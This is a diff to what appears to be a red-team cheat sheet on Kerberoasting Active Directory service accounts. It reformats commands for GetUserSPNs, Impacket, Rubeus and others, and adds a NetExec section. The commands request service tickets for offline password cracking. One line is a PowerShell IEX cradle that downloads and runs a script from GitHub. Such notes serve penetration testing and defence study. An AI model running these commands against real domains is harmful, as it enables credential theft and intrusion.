@@ -99,7 +99,8 @@ Get-SPN  -type user -search "sqladmin" -List yes -DomainController 192.168.1.100
 - Focuses only on accounts that are users 
 - Have a much higher chance of cracking 
 - https://github.com/nidem/kerberoast/blob/master/GetUserSPNs.vbs
-- `cscript GetUserSPNs.vbs`
+
+`cscript GetUserSPNs.vbs`
 
 ### GetUserSPNs.ps1
 
@@ -107,17 +108,17 @@ Get-SPN  -type user -search "sqladmin" -List yes -DomainController 192.168.1.100
 
 - Tells you the time the password was last set
 
-- ```powershell
-  IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercon
-  tent.com/nidem/kerberoast/master/GetUserSPNs.ps1')
-  ```
+```powershell IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercon  tent.com/nidem/kerberoast/master/GetUserSPNs.ps1')
+```
 
 ### Impacket
 
 - Used before on red teams 
 - https://github.com/SecureAuthCorp/impacket/blob/master/examples/GetUserSPNs.py
-- `./GetUserSPNs.py -dc-ip [ip] domain/user` 
-- -rewuest flag will request all of the SPN tickets in John the Ripper format 
+
+`./GetUserSPNs.py -dc-ip [ip] domain/user` 
+
+- -request flag will request all of the SPN tickets in John the Ripper format 
 
 ### Meterpreter/Mimikatz
 
@@ -160,6 +161,13 @@ This will be in the john format by default but `-OutputFormat hashcat ` will use
 
 `-AdminCount`flag will only kerberoast accounts with AdminCount=1
 
+### NetExec
+
+```
+nxc ldap <IP> -u <username> -p <password> --kerberoasting <output>
+```
+
+
 ### Rubeus
 
 https://github.com/GhostPack/Rubeus
@@ -170,15 +178,15 @@ The Rubeus kerberos attack tool has a kerberoast option
 
 Kerberoast an OU and save as a text file:
 
-`rubeus.exe kerberoast /ou:OU=TestOU,DC=test,DC=local /outfile:C:\hashes.txt`
+`rubeus.exe kerberoast /ou:<ou> /outfile:<file location>`
 
 Kerberoast a specific user:
 
-`rubeus.exe kerberoast /user:username`
+`rubeus.exe kerberoast /user:<username>`
 
 Kerberoasting a specific SPN:
 
-`rubeus.exe kerberoast /spn:blah/domain`
+`rubeus.exe kerberoast /spn:<spn>`
 
 The `/nowrap` is useful for cracking as the hash is on one line.
 
